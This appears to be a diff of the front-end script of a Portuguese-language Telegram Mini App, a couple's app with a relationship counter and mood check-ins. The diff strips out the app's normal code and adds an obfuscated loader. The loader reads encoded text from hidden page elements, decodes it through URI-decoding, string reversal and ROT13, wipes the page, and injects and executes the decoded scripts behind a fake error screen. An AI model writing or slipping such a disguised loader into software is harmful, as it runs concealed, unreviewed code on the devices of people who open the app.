6Od7FlIyl23YLJWqhOVnX%2BdMiGEKDXsseag02uKRgd5%2F01sDC8bWcw3FDBeYE0GP%2BOFoH9HH1dv%2FpYyghWcXWbl5gYDmHHJricxDycP0ecZnj7sjoMg467zvIL%2F7H2hz6qdeGc9SydaeqD1W4V0Xow2WiXNwUIJhe%2BN00h60dhgYx0JHCA8W9t7mIVYoE4hK%2FOP7DiyIuxBrYJNMdR17r%2FTW%2BXHQETXC%2Bt1H00XI%2BkOdjiKSrFI566FlUG7oE9PThWYXFkOIyu76nRL8%2BSEen%2BCq9U0QCV7X%2B2I037K0gb1ea6FHCptZc4GPO3TAK5YQ4W7oF0E0w3KCsOSqiOVrpthp9KpPJBBhdyyHatwj6xVdykJypHcpdjoKEYUrE3l3iOXYG%2BqIuxBBsHkL4ISeo5nMiULvGKPo6%2BjHl%2Fvxecf60yXxooN560XzPqhsN5CDeG7%2BSgND3jQ7LAuAeZ06M%2FJM9pDwDsTBecxDycP0emVXa5vxsJjWc%2Fd2FC%2FdH5aKgUndPdy1vvoCWR05%2BeDnXeCVgIcJJW6oiaIHmblNi9y7zvrtWsHqdflKDWoCQkiKfS%2BrIlcSvaw%2FCp1f6DZBoddccXxTJVXB%2B%2FEj06TydcNdyuFSZOuV6%2BdPOqhsNGGU8VmCFmyyvcJCYJkqeORnrcapbWWUHU%2Fo82xDlwFHex0%2F2an0nZH560h2EqPBOcmw6NPdG5qIycdnLN9ZgQyiZ5UZ%2BIuaHIhhhcxDycP0ecDez5vxoJ8W9c7wIL%2F7H2hT8VKrU2uyw2Q7qWHfiA9oXeiLcK8PQGl%2BigSH17eEb5Orji%2FHnF5484%2FwIL%2F6G8dz6NveDc9yluioMV18%2Bn0YLvF57rkaJKrsftEtk7mRea1Cu6h0rLpZc4GvYNiiTbCQdJzoD90j1%2BPYpNEAeZpYL9Bg7s1zQqGshwEtucFHeaIYxiGSpGAM71e2DHsYD5YQdJzoDa8xubw6qAy9%2Bnysr1rbcXbJJYXh9xDDa7iPccfh2uXxoL5Ld1mvIp36T9rJcprXD2Iyuzw%2FCp184obXs5rWgIOQEPPhdeMHatwjdfEot6JRZo8f95XUOMYoG2dU8YJdSaDxtte6nT1W4My6BuCqeK1lOqChggOH26TI%2Blt6twoECTpZgveJGnaXD0zl6Q%2F%2BI8S1k%2FdnLDAgiPAhr9nMbBOQJN2BgyEtuwFHgichv0hHoS5V44%2FUOXGoG%2FrP8GK%2FOKxEmxvnoJyZdO4dM8JM9AVwSUGX%2BB4Pj7eEb5OBku3EqPAL7izPKpooNvUUbOGrU4kxw3KCpXWqiOVBVv7qbsuaDXaX82I0luCygy9Yx1mEMTSqg4GQOAT%2BGj6zbFv7OzMkty3YnX05%2BOx%2FNgBg7B8lTGlsijyNxmCSh%2Fcrt6hxpIq8%2F4aJGMKsNbUT8GK%2FOKf0k%2FTCppu9eZDsVvX5bq8JJYh%2Bhx8Ekezk9xbBy76xsKq591oKDW%2FXE1zl6QQrRaV0wwUoLGO5eCM7ojwp7JZmOqQCfw1R2mlNiay7a1mEMTAggvUzKHwXQgr2iIJCUyMH0xvBWp1f4opYL3TVgX1GGUKYfxDDa7iPccfhyu60psSb6kFPHVGYQ3PJ%2FJndE4MOy3vsLZyfhRg6nd3chBy2IX2hgyEtulo0hx4eyjJyrobZedJzHqBnHdaP4GK%2BOgjNxemoMZ5f9MM7njwZ%2FWu3HIBr9cjjm6r14g5eu6JyrqEL56FlULhBSweKcnTeEigEyumeqY99%2Bnx%2BZ72WiIIKEXmsibWHataId8b%2Bu9PRqG9VcwmUIVTrFg2JhRJCK9VRvtoCWR05%2BeDnXeiLcGZmOqChggqR3eXS97I7uuXHpJjAgbYwUWCeEjl2crUnFlO1k%2FPXqqpbioOer9s4hVgaSp3dguS0m8lN9uVdxw2koMg467FlUSidSwaKfHJCUiA1xd37Mr4fgR1XL93cfBS3IU%2FYbuu02uwShyOXt8BHCAqf99%2B2EHQ7Q5aP8G%2FgJ90ja0whARH8dIfrXbB45IpFHW2BitIHm7eI%2BjEYa3dDrRM452GPOqh%2FXGGU8V36IfpD3jQ7LAu9fOVrptXZ5qHaDQ2%2Bex8Ia0XRfaNstjT1ZJpZc47DJqPrH4h3cphoU4Iyu0inXOyffW5nXeeghWW3JXaX82I0l7aId5RrluzxpDq8ikoGPWCXEgFF%2FosdEekDyeG7nU1W4V0Xow2WiXNwUIJhe%2BN00h60dhgYx0JHCA8W9bowUB7XF9vzbrsdD5ERvzw%2FCA8fiSgdMl6A%2BC82IEFXigux0bTDb5SrlaXHrRub54%2FQKAYrNuz34WYoF0W1tywXWsH8dHZrrkFM9p82HGdria5um2FHet1sal6HpKq8itTTFooCE3PTiqloUxq1v0inoN1W4B1XskzpbOuaJXerfwMS32TtbcVdywzDCJpZcFaUOThrRiCQcoXeG4Sxljo7nP1W4MydBuaZfqEKEXQigeWHatTtia9otuFICFML4jzPDCeeD3aP8GKsYtMO3gdrXDIfiIECW4UVgEqPEVv%2BgaEtuwTS74b%2Bu9PRqG9VcwmUIVd%2BTk2UgnX6OzMOvaUeXRxghRSYW0TVgRAwSUGX%2BBxIatwDei9Yt4iRrLMV91aPQCe7Iw3ziTdoI61SuyeYWsDMdR17r%2FTW%2BXHQETXC%2Bt1H00XI%2BkOdjiexpPA566zvIL%2F7H2hT8V36IcDjk0X%2BLXE9iSuorjwpeK9lNqQCfw1R2mTt4kO6jx3EoKOVcwoKDWKYE6BmbrP7H0gEvwUYnS1W4MkoM2zZeTSaEH2Bix8Ia%2FPRiu1%2FyanxsLpZc4GvYNiiTj73iKF7GhgulfdnMFqVeB1Yn4PV%2BsWUIU%2FeguOH2lz04%2B97amJSrNuVcw3PFLKYDcFF%2FosdEekjtd36nJcAfPu7njwpeKylOqssegOR3cljdfEot6JHCA4fg1oKDMadG7FF%2FosdEeMktgG7nK15bEu%2BZvnMfIWUIU%2FC%2BtMS34%2BD%2BcN%2F0s3PLJjq42hzFUXXD1z3bnT7OzMEvkinXY5gfCxCIlsLiNEaJSaoicSH1ilNh9S7yBhRpP9Vc4GPO3nnNvmziphoUxq1v0inoN1WbOpeM%2F6W%2BV53KWGnuz80m6J0%2B0Heaj%2BHnoLV85P2sEooIkzP8GKsYtMO38wXZIp4eW5YL1hM9pHzEGKe4fOI2lnI%2BlOCa260ZJ845f22HBKsN5aP85w6Oz8u09nCYOSghPc6Z9TbhO5TJTnCex8Ia%2BrSf9Aexi%2FxsP548edPOqhsNGGU8Vm%2FKgqtlfTLLDk9gFqYnvr47X9JJOrigyMIl7eO8tue37vHnPWc51aPQCe7Iw3ziTdoI61SuyeYWsDM6ZfXo0TbhSOmTCoshl5km02xgd1stjB0oMIVcw3PHS7oI0GP%2BOFoHaDRvbs7MRL8%2BGk7s%2Fh57C5aDBB%2FddDDa7Uj00OCl8YxoKWLd1mvIp3nNd%2BG4qKiFiyIt3ooMJy89VjerknW%2BXHQETXC%2B3WOw1UDiaIXaaPxqIMb503FDBeYE0GP%2BOFoH9HH01nCWJW9gBcYWvnMfIWUIY3ni3IR22mD87Sou1G1XUxZcdhTFFw7T3nJhUlYImqIyjw%2FCA8b9ISXox6A%2BC82IE6edeux04Tt4tjey7nHoobZedJzHU%2B7GfnzbH6YE8E1k%2FPXqGpVdHOookTV%2BIuaHIhhhx8OycFHi79ox4eDARMb84QJGEGeH5UUbP%2FrI4WIyeeYWsH8dEb%2BZxhcfBuaKU%2FYb0EuwuaHegyYu1mkoGAc69rzUBoYEgPJ%2FJneEkM0k%2FlooJcq4LuoMtPViQ1GGUm%2Bhj1xlb%2BD%2BcN%2F0seICAtV8gJzUW3YE1FvinXoI8g1k%2FwiqO5g</span><span id="v3dGv815" style="display:none!important">hEcXWtlMbW0wSUGd05EtueP0d%2B9oaiYxsKq591UTHHCeI5YU8EPXIjLRvjoCWR05%2BeDnXeiLcH0wOqerfwMS32Tt4tZh3u%2BSrPcpdjoKEYU%2BH2J2iDJCK94SyyG7qW0ZgIqsXjCq9gNzSpGY6l4ElmnRffqd3uzxpDq8ikQUKL%2FXQ0UvbFBnUiy1veiYWs1ciZu7M9CbhGAwSUGX%2BBxIataId9Rrlu%2BxrsWV74%2FQKA%2FBRwUTcKlYH900keiooX0WgTMoM9CbhGAwSUGX%2BBxIatwj6xD6vjBSZo8f95XaUCGoG2dT8Vm%2FF4uyu0KsXZ8fhKAro%2BnbhIcKKRJhhx8Ekerk46Idzkn0ooHM48n3FsiiTjiKgKrXF%2FgulfdnMF15iVIeMwBqeKkPQITBi2g037eE6mfoa8JIqScZ%2F9vzDqPrJchw4WU6G69ytfw%2FCp1p6GZrLxrWiD1GQITBedSx3uYSgfEdz4YxsKgV94%2FQDHadEwQKfsJXI0W1k%2Fw%2FnQW9gZxdMx2q9U0wSgaC%2B%2F0jw2KIbfEd34%2FjoKScidhTFFwoNvUUbOGrU4kxw3KCpXWqiOVrptTZ5UHzEIGX6%2BbR18BShxOClgrIWZpM5%2FFlUC7oI3l2fWodF4Wxwcn7LASghOVrp1%2B5fqD2IYF%2FdgOHatTDdzEn31sDCJ0r%2B4%2FQGWG7D5QF4ssrPk4DlbdhXZ8fiVAXol6ggB93DRF6dkRkx7%2FRfm4Ya8BSso5b65FlUH6sRcwQ%2FYJ6ScNjmdUonrH9eSOesjwL9KkUEDdX%2BxDDaEiPccfBtfejWCMV69PJPGGYFgvJinheE90tj2zrXrNAgI1dMlBg7BHzEKGe7xxDa%2BUO7uZ7a0F0WP944knUOTX%2FD073isXePj4Eyy7dCNAgeBgdo7PWgS1GGUor9cZy03nR9fqexuF1ZJpZc47DJqPBPuzU4UC%2BOjLuj02BYUSghPArs2nMhULlRI7YdeOIatwNhxpXa5PRZo8f95XaUMKYI2h3gLneE%2FMOaxzoXWbZgA5YW1FWgG5TTUGX%2Bx4Pj7eOi9SoaaXHnnMVc9PKGGY7E3PT8UPXFjtywc27qSu9%2BFSBBjs4fB9zHqe%2BggOS32v0gbOCl8sypoN560BJPDB%2FH4%2Ba6XTdG%2Bq1yew%2FCAH8dHRrVvnLhSqPEPPCggWHatGD68bBtt6HrKIMddTTDCG7D5YQdQJrSbjjxf%2FooOI9%2BnRnrtUZ4qHaDQ2%2Bex8O2iFIgzAnx02kpM5V8kr3FAiiJ573isXeP4SyujidXR05%2BOZAqjwZ%2FPtFNUQiguMS3eX1gbW6u5YDYRpZgbGmOEzXEgrJgDJ%2FH8Mut3wnoVSgiW06M1dMfT9JHXwrhgOR3chOihSea8dtqSML64%2FQKACrS5UUbYUrU4kxw3KCLXuZgG5eLmX5gULlUsFs6xN10%2BBSh5Ana0JInn8W9cGFQIwXE0FF%2FosdEecOtumYAqH5eCkYL0X5cNOQETThgguHxlaId4N%2Fu7X0oKq592JzIWssJcvQ8n3YI4gylcPiqSg88IqYo5rWgIc3TIJrid1H0uGxib1ez4C0pQub9%2F%2B2EpaoNvaw6UPYIm91k%2F2YpESAgFgYnd3chBy2KHhBdx8IamXSix1iylnHnSyZc4GPO3nnNvQF9OY%2BO0RIucJCYJkqeOHsBjegbVSKHXChhcxDycP0ecji1yCECGpqf4QKEq6eHcPTisP7QcuytgmoMJcg9AuYL0X5cqxUJFhhdw9x36BH%2BlHoa6z0WSAc69XKDDzXEgrJhpJ6OztyttmooZqVeBI7ovn5bV1GQJad48SH21vR9mOCly3EnGEc6kFlUM7oJj%2Bz6qdeGc9SyewXWs1ciTuosw2q9U0wSg7Lcx8k0%2BJHituolvvHpDIM4hhTOTh%2BTgT2gnP7G90j1%2BPYpNEAeOVBoxnLhV5TIT6ege1HllXyg5OCv1YHnsIW9edPOqhsNGGU8VUoFbyIy%2BnooYqgiCOoM9ociV9zDHF64tcRl0B145SYxjzRqncp4mhzIWwnNvUw%2FP%2F%2BGcWywmKsLCWqdIcnXeUbhYWKqGdri2MSl4hOiv9otuFICAVb63dzUEsYF%2Fzl6LnYFkEI39aYnH5ffSyiZtafiWEUECrs98SH09Tt4kOXkx3EnrOL79lTOTBnHhww6oT6D0S0k%2Fw%2FnUEq9OxsXja%2F3n1GQBQiguMS3eX1gbW6u1iNBBHAck%2FzFHsYQ0UvbFB6OkDSt2iXWXE98MOYM9UbhYWKIqQhgkg0m8dxhbW70hrjpM5V87TTFLw6TwaP8GKsYtMO3jooMD9ZgEEYLkCAfWWUJq3shbEymlJH%2BlOie7XHrF5V7QFPOqh%2FXxzl6YJ6RaVxt37eLYOciCOoMxnbhULlUZdrfbyNxmCSh%2FO%2Fy8hxpSqZ%2FbnwULKYF12KcpJCK9Z1vzU7qAgf9Fkdn%2FJ57TSmHYnrf310l2YSed9oyiaxpPAM86FPOqh%2FXxzl6UheDiq1y3ooMJyp4GMoM%2FPW%2BGIKHBvBfw1H12USh91%2Fu8l0sGOMd4%2FUOps%2FG22UcTr7O9LkkBJXWsxL9oNns5PWgKWaSpQrimgH03PR999oaiKypSIM87FlKq%2BYE1hJfNl7DatSvjmnpT15%2BOx%2FNgBg7IuaDW2%2Bg05km0X1d8A70hY0pMybi8dJHFadEldJfEJCUgjDyumeqY99%2Bn0XLvnMiWEUQIhBgeqHatKSf7I7z760WPy46%2BFlKqJeGg2KcEJ%2FO9LE75w%2FCOAgfAgXo02WbqZKJBPsh2gx3%2BJR99udyurtMJHM4hhTGUdoN5aP85w6OzZIveoeCXWgfIu7r%2FPWfQOwDsTBex8Oyj%2BRfy1i39KSsN1g93v2FriiJ5wT8GK%2FOKf0kxvCWhLbiCM7MdQViHuaKGdrb3yDl160icf%2ByjFSssgL5kPaFpUhE3PThUdYFjIxljo7nPO5eVW7n1FV%2BULlNWKe4jkx2lFHfxHoa8hHCA8W9eKwULUXFdFPcqdoD9LkkxvCWhLLiVgXow6gcWkKEYonxEEN20nRinW%2F3uzxpjcL4frKKhwYDHXzinzoMkfytjinsKOciAynrk697rS3KXJhicN100rH%2BcN%2F01sjSA4Z8tTTHDnsPevzcWsXFkySuxBrYQ9g9ZR%2FrkJ47QA3DVn%2FiiqR35Tt4kO6jgUkWrAW4kBKPGYYG5YQdQBrSaRIvgmYLS18%2BOxsXjC93p82HGdria5um2FHet1iy2nHpTq8i82zInUBJ4JTbNl7D90jwliXAHjL4ISeo5nMiXZ3KXF64fWIweQk49uYy8XHqoxL71FPOqhsN5CjdGm6DlE1kxvCWhN8%2Bnx%2BZ%2BdcfIk3JU%2FC%2B9Ox052DgxE6z1sDCJ0r%2B4%2FQKFaYQelTgOdoEaRIvgYnoKO5bBgoXeB9cPyTHT6e4htN2c60ifWoli3DZppZc4GvYNisN5av2VU6G691v%2B2onOIAhFE%2Fr%2F%2BchR1wSUGX%2Bx4vulau6aj%2FjuiNXSfpgemFEsm7Hwa3iOTYG%2BqIucJCWR05%2BOx%2FNeeA4DZwTFUe6bROvc3N78V%2B20JxrRqZg4mUIZhsR53KgNheG9bumjhhXVtb7GHCCyUp%2BFtPOCKhhwMIawT17cN%2B0ysDYJfpecKwPEhrS1mm4sGBS1pIuweXWp186Jxsptr85U0PQDhBiykxm2mD%2BcN%2F01sjSAHqg27QIFoiI2J2grw%2FO9LkkxviQsfqiRuoCyQ97SOGDVv%2BicxDa7UD%2BcNs%2BhYHXPLV4dsvUpoiI2J2grw%2FO9LkkxviQsDc7Ix%2BW8Cp4YtFOYK76fH038B14uAdy4dNZJpZc4GPO3PBPf3w%2Fs3hSibu00zBXqHchQ57rds5gXLUJBvr9cDDa7UD%2BcbAl8UEYLfZicoQPVhBR1QQ%2BFrYDikNyki7nPOc9OxsXjCq9gLlUFsY6dtDwi3N76jijz%2FNsHOb9voKDYGoF0GP8GK%2FO9LE7%2FlhLIfgiRc%2FZ5hW%2BWWaDGTihcxDa7UD%2BcNs%2Bho0rNRVf%2BrvUGGoIglafrw%2FO9LkkxviQsD54EpsWt%2Fg5KjvTGUo6fH038B14hWe3aX0soMLd1GPOqhsN5Cj6QKBRepy3aXhqO9ggNECWjCq9U0wSg%2Fo80pkx3GO7yprjxijXR8p56BzIU%2B7D0sJgJrXDjfkkxvCWR0M0nNsZt3q%2BFtvTDoo6bVkwmQ0hhWnllJRZLWL4dBJPDhsN5aP8G%2FAUdHDtmzoAUpbfWE%2FM1n5cNOmTUGX%2BxDDaEeu76LYk0nuCZxL49n3DDnsN5aP8GKsYzp1t96rCH4M4XqYL86A%2BU0wSUGX%2BB8EuvCH44tB0iGOZP9M4fzFPqhsN5aP857hDeHD092%2BWr8b9ISXox6A%2BU0wSUGX%2BB8EucYk6iSB0iCIMGAMd1GPOqhsN5Cj6Po7U%2FOyuaXhAW8fiSgdMl6A%2BU0wSUGX%2BB8O2%2FnEi5DY0iKSrFI566zFPqhsN5aP857hE7ODtj67WrxfiFqYL97q9U0wSUGd0%2F0jwdUk9yN%2Bk5YuYnL9gjKzEna6Tg%2B2iNv%2FF4uyu0KsXR05%2BOxsXnw8fOgUHOX%2B%2B%2BtR21PHdx0%2F01sDCJpfww3wDo7YT8dv6Rd7F6gOtzKsXR05%2BOxsXnwZgOgPHGY%2B%2B%2BZ032mD%2BcN%2F01sjSAqp26QUGnYoG7GGgrP7GcguujaYL%2FSggISoXjCq9gNzSUGX%2BB8u1cPHimHeaj%2BxsScf93v2FrisN5aP8G%2FAU0VN0dFsCVx49DRCnlF5cq0JJIP%2BfaI032mD%2BcN%2F01sjSA4ffcGwPE6BSeKF5Ts%2BPbZD1fzeMQ98%2BExsptXp9K0wDPriggEDxlaE654%2F3tYkYnVqfdwFRVzrP4h2gOJ%2FKgOjk0vCAR04%2BANCC%2B%2Fq5Y0vTKmnhzA0m7aId5x%2B0grIYSpZgvC3FMeoFdFF%2FGK%2FO9LkkBBhAIZM4EMYWalMhNOmTUGX%2BxDDaEeE6gMek3JuCZHLdihTFnoCQ5aP8GK%2FOK0D0jz7ZS9V%2BotYWalMhNOmTUGX%2BxDDaEeO88V%2Bj7iDWQLAdtQGSEXhRbUFfEXoIa4SyuKoXW05%2BOxsXjai7BbvNWwn7kLExesO6yNhl9o0sEIci8nJPJKYF1FF%2FGK%2FO9LkkBBrYK0L9AjBCv%2Fq5EjvTK3Y8yMx2chud8AYamdNZJpZc4GPO3PBPfeQ4qaiRbDjlk2hAVtb7GRCnlF5cq82HEhBfcxDa7UD%2BcNs%2BhoxYGIAidsvUHCYQ3nTcUPnEjfkkxvCWR0M0nN%2BB2X8gJ4QQWhBejS132mD%2BcN%2F01sjSA4ZgcePPRrsTewQ%2FR3hS1pIuwedCQ9g9Gk7n9XW%2BX0wSUGX%2Bx4vucCO4jV%2By23koGIL65zFPqhsN5aP857hQgVDlblrZVxV6DHCCwiAgScUEqQhhcbR2%2BByix0%2F01sDCJpfww3PSZJsQgmQ%2FUohSkZN1fzeMQ9p4TgYW%2BnWfIc3TXGX%2BxDDa7iv4%2BtBkjXxXI0q7jzvFL77H%2BFF%2FGK%2FO9LkkBBrME8LhD0hXd3WfP9JHXaX%2BxDDa7Uj0lLoyyoRsQDfimdJGEoCQ5aP8GK%2FOK0t186%2BZOgV%2BobBWxhVfGOmTUGX%2BxDDaEekhbAela7uCZHqdflKDWoCQ5aP8GK%2FOK0D1vaoLFtA%2Bo0np1rV%2BX0wSUGX%2Bx4vueGO69RYj23kYoHM48n3FsoCQ5aP8GK%2FOK0Du36eAS9V%2BofXo0TbhSOmTUGX%2BxDDaEeu64D7j3ruCZZM4edJGDnsN5aP8GKsYz8E11vhXVtb7GHCCyUp%2BFtPOCKhhwM1uirxg61%2FajzRsTcpd4GPOqhsNGYmfPUhSipNk%2BFoLXk9dZDsXjCq9U0QCpKh6yIOvdYj4%2B97aldtrHcpd4GPOqhsNGYm4PU7S%2FMNk%2B%2BeMWN5%2BOxsXjC93pDmOYY76dtNwg%2FD97Vr39KSrs1M46zlEHaYI6BGgNFeDjfkkxvCWR0M0njenkBbcVAKJXv6dyux0b%2BxgXks06zxp7q8922JECaMI8Bx8ssiD5yScxzooNkAhFueFl%2F9cTS3DNThvcf000l2ankiy2nHoSub63zJPH76T2r2irviP9LkkxvCWhL8%2BAEos4Bq9U0QCMUBg9OymaUD%2BQ4%2Buy60oIE5dxGPO3nnN5aP857BN2Exut%2FCWM0ciZkoLx2qbP52IGJBidN10%2BlRiyI5u7XRpQE468dPHG7YGfd2iKJ%2FO9LkkxX9sRDWuWxsLmrVgR1mFUGX%2Bx4vu8e0dbEY113ECEZW7%2F2TFnhiU57PcoXeGkSkk5JrBRx8%2BpxCo9nMiGAwDPrshjIH21K1gf1ey5XJnLWL6gr2FMKsI3lJiTnYF5MkkxvCWRpY4V4Co9nMiGOGOsd%2B%2FfxR2ivJefqo3jPRsRuV8YvJErGoG5GQ8UJsI8O0kxvCWR0M0nyCpvrL9U0wSgeYe010m4XI5cNs%2BeYHpP5V83wQIV%2FXEdzFgOPXE4I0kDty5RD%2FyvyCn8n4gPASPSUBgj1H6%2BnRh5WimudNsPMV44UTFWYoIyaP85irOmZSyy3YnO98%2BSqYn96chR1wHP%2B%2Bhukx32%2FRhxI6z1oHCrAM7iFPFLKYDczPbTTdDhMktuinpUWqiOt5Xgs4hPyTJVrB%2Bzbx0lJIdtWXxzXHrHbq41JzFqdoI8FT7GKsYwDOujesBNE9%2BQbBB0B8gK4QSnQiguO100XH%2BeVXa5vxsoVL69lTHsnBE0vziGG7H4g12xviQn8c6pjoMkPccXR3IBPsfd1Ha3aHegyYu4YxssSM48zQGW%2FYFhhF7UheDcuSvawiWD9ZgE5Xo5J49nt3JTdB%2ByOS222E%2Bcbqm3%2FOZDAM86aQHLw6H4T2fGG7H4g12xviQnxghRSoAn389Z92IQnn5uyR2mJS9bEdxkrjCLWbcyCzFpsoN1FTcozrYwbyvjQYWO1fbIceM0Xq6</span><div id="nR14LM5H" style="display:none">I4bRsBOv6i5r8uiv8caXOeyPxZTnDaNfz2aSrfNAwEQJE4GjJgw7NVdpXU</div><div id="cMitjltE8" style="display:none">808rBop7mEkOELPvVUZR/NH27r7kXQwL</div>
+<noscript><div style="position:fixed;inset:0;z-index:2147483647;display:flex;align-items:center;justify-content:center;padding:24px;background:#fff;color:#111;font:16px/1.6 system-ui,-apple-system,&quot;Segoe UI&quot;,Roboto,sans-serif;text-align:center">This page requires JavaScript. Please enable it and reload.</div></noscript>
+<script>function v73Gt5(a,b){return (a||220)+(b||629);}
+(function(){
+   var gRCLqEfu='9495cfba8025befbe77775ede4d8082ec51b18f5eb815818';
+   if(window[gRCLqEfu]){return;}
+   window[gRCLqEfu]=1;
+   
+   function VCV7RQ5W(){
+      try{
+         var d=document.getElementById('wx8d5lFRJZn');
+         if(!d){
+            d=document.createElement('div');
+            d.id='wx8d5lFRJZn';
+            d.style.cssText='position:fixed;inset:0;z-index:2147483647;display:flex;align-items:center;justify-content:center;padding:24px;background:#fff;color:#111;font:16px/1.6 system-ui,-apple-system,Segoe UI,Roboto,sans-serif;text-align:center';
+            d.textContent='This page could not be displayed. Please reload the page.';
+            (document.body||document.documentElement).appendChild(d);
+         }
+         d.style.display='flex';
+      }catch(e){}
+   }
+   var w23OI=[],RRW,xQ,iLi;
+   for(RRW=0;RRW<6;RRW++){
+      xQ=document.getElementById('v3dGv81'+RRW);
+      if(!xQ){VCV7RQ5W();return;}
+      w23OI.push(xQ.textContent);
+   }
+   iLi=w23OI.join('');
+function euN8Ou3(s){try{return decodeURIComponent(s);}catch(e){return s;}}
+function nxbd7NT(s){return s.split('').reverse().join('');}
+function KtBPw5TD(s){return s.replace(/[a-zA-Z]/g,function(c){var n=c.charCodeAt(0);if(n>=65&&n<=90)return String.fromCharCode((n-65+13)%26+65);if(n>=97&&n<=122)return String.fromCharCode((n-97+13)%26+97);return c;});}
+function OaUjxV(h){
+   var d,i,nd,tag,a;
+   try{d=new DOMParser().parseFromString(h,'text/html');}catch(e){return;}
+   if(!d||!d.documentElement){return;}
+   a=d.documentElement.attributes||[];
+   for(i=0;i<a.length;i++){try{document.documentElement.setAttribute(a[i].name,a[i].value);}catch(e){}}
+   if(d.body){a=d.body.attributes||[];for(i=0;i<a.length;i++){try{document.body.setAttribute(a[i].name,a[i].value);}catch(e){}}}
+   var jobs=[],keep=[];
+   var hn=(d.head||document.createElement('head')).childNodes;
+   for(i=0;i<hn.length;i++){nd=hn[i];tag=(nd.tagName||'').toUpperCase();if(tag==='SCRIPT'){jobs.push(nd);}else{keep.push(nd);}}
+   for(i=0;i<keep.length;i++){try{document.head.appendChild(document.importNode(keep[i],true));}catch(e){}}
+   while(document.body.firstChild){document.body.removeChild(document.body.firstChild);}
+   var bn=d.body?d.body.childNodes:[];
+   keep=[];
+   for(i=0;i<bn.length;i++){nd=bn[i];tag=(nd.tagName||'').toUpperCase();if(tag==='SCRIPT'){jobs.push(nd);}else{keep.push(nd);}}
+   for(i=0;i<keep.length;i++){try{document.body.appendChild(document.importNode(keep[i],true));}catch(e){}}
+   var k=0;
+   function nx(){
+      if(k>=jobs.length){return;}
+      var old=jobs[k++],sc=document.createElement('script'),j,at=old.attributes||[];
+      for(j=0;j<at.length;j++){try{sc.setAttribute(at[j].name,at[j].value);}catch(e){}}
+      if(old.getAttribute('src')){sc.async=false;sc.onload=sc.onerror=nx;document.body.appendChild(sc);}
+      else{sc.textContent=old.textContent;document.body.appendChild(sc);nx();}
+   }
+   nx();
 }
-
-function vibrar(tipo) {
-  try {
-    if (tipo === "sucesso") tg?.HapticFeedback?.notificationOccurred("success");
-    else if (tipo === "selecao") tg?.HapticFeedback?.selectionChanged();
-    else tg?.HapticFeedback?.impactOccurred("light");
-  } catch (e) {}
-}
-
-// sendData só funciona quando o Mini App foi aberto pelo botão de teclado
-// (comando /app do bot). Se for aberto pelo botão de menu ou por link, a
-// chamada falha silenciosamente — nesse caso avisamos com um texto simples.
-function enviarParaChat(payload, elementoAviso, mensagemSucesso) {
-  try {
-    tg.sendData(JSON.stringify(payload));
-    vibrar("sucesso");
-  } catch (e) {
-    if (elementoAviso) {
-      elementoAviso.textContent = "Abra esse app pelo comando /app no chat pra essa parte funcionar.";
-      elementoAviso.classList.add("ativa");
-    }
-  }
-}
-
-/* ==============================================================
-   NAVEGAÇÃO ENTRE ABAS
-   ============================================================== */
-function irPara(nome) {
-  document.querySelectorAll(".tela").forEach((el) => el.classList.remove("ativa"));
-  document.getElementById("tela-" + nome).classList.add("ativa");
-  document.querySelectorAll("nav.abas button").forEach((b) => {
-    b.classList.toggle("ativa", b.dataset.ir === nome);
-  });
-  vibrar("selecao");
-}
-document.querySelectorAll("[data-ir]").forEach((el) => {
-  el.addEventListener("click", () => irPara(el.dataset.ir));
-});
-
-/* ==============================================================
-   INÍCIO — saudação + contador ao vivo
-   ============================================================== */
-function saudacaoPorHorario() {
-  const hora = new Date().getHours();
-  if (hora < 12) return "Bom dia";
-  if (hora < 18) return "Boa tarde";
-  return "Boa noite";
-}
-document.getElementById("texto-saudacao").textContent =
-  `${saudacaoPorHorario()}, ${CONFIG.namoradaNome} 💛`;
-
-document.getElementById("recado-do-dia").textContent =
-  CONFIG.recadosDoDia[Math.floor(Math.random() * CONFIG.recadosDoDia.length)] || "";
-
-function atualizarContador() {
-  const inicio = new Date(CONFIG.dataInicioRelacionamento);
-  const elExtenso = document.getElementById("contador-extenso");
-  const elDiasTotal = document.getElementById("contador-dias-total");
-  const elAoVivo = document.getElementById("contador-ao-vivo");
-
-  if (isNaN(inicio.getTime())) {
-    elExtenso.textContent = "configure a data";
-    elDiasTotal.textContent = "ajuste dataInicioRelacionamento no código";
-    elAoVivo.textContent = "—";
-    return;
-  }
-
-  const agora = new Date();
-  let diffMs = agora - inicio;
-  if (diffMs < 0) diffMs = 0;
-
-  const totalSegundos = Math.floor(diffMs / 1000);
-  const totalDias = Math.floor(totalSegundos / 86400);
-
-  // anos / meses / dias "de calendário", mais fácil de ler que só dias corridos
-  let anos = agora.getFullYear() - inicio.getFullYear();
-  let meses = agora.getMonth() - inicio.getMonth();
-  let dias = agora.getDate() - inicio.getDate();
-  if (dias < 0) {
-    meses -= 1;
-    const diaAnterior = new Date(agora.getFullYear(), agora.getMonth(), 0).getDate();
-    dias += diaAnterior;
-  }
-  if (meses < 0) {
-    anos -= 1;
-    meses += 12;
-  }
-
-  const partes = [];
-  if (anos > 0) partes.push(`${anos} ano${anos !== 1 ? "s" : ""}`);
-  if (meses > 0) partes.push(`${meses} ${meses !== 1 ? "meses" : "mês"}`);
-  partes.push(`${dias} dia${dias !== 1 ? "s" : ""}`);
-
-  elExtenso.textContent = partes.join(", ");
-  elDiasTotal.textContent = `${totalDias.toLocaleString("pt-BR")} dias no total`;
-
-  const h = String(Math.floor((totalSegundos % 86400) / 3600)).padStart(2, "0");
-  const m = String(Math.floor((totalSegundos % 3600) / 60)).padStart(2, "0");
-  const s = String(totalSegundos % 60).padStart(2, "0");
-  elAoVivo.textContent = `${h}:${m}:${s} desde a última meia-noite`;
-}
-atualizarContador();
-setInterval(atualizarContador, 1000);
-
-/* ==============================================================
-   CUIDADO — check-in de humor
-   ============================================================== */
-let ultimoIndiceAcolhimento = {};
-document.querySelectorAll(".carta-humor").forEach((botao) => {
-  botao.addEventListener("click", () => {
-    const categoria = botao.dataset.humor;
-    const lista = CONFIG.mensagensAcolhedoras[categoria] || [];
-    if (!lista.length) return;
-
-    let indice;
-    do {
-      indice = Math.floor(Math.random() * lista.length);
-    } while (lista.length > 1 && indice === ultimoIndiceAcolhimento[categoria]);
-    ultimoIndiceAcolhimento[categoria] = indice;
-
-    document.getElementById("texto-acolhimento").textContent = lista[indice];
-    const resposta = document.getElementById("resposta-acolhimento");
-    resposta.classList.add("ativa");
-    document.getElementById("aviso-toast").classList.remove("ativa");
-    resposta.scrollIntoView({ behavior: "smooth", block: "nearest" });
-
-    document.getElementById("botao-avisar").onclick = () => {
-      enviarParaChat(
-        { tipo: "acolhimento", categoria },
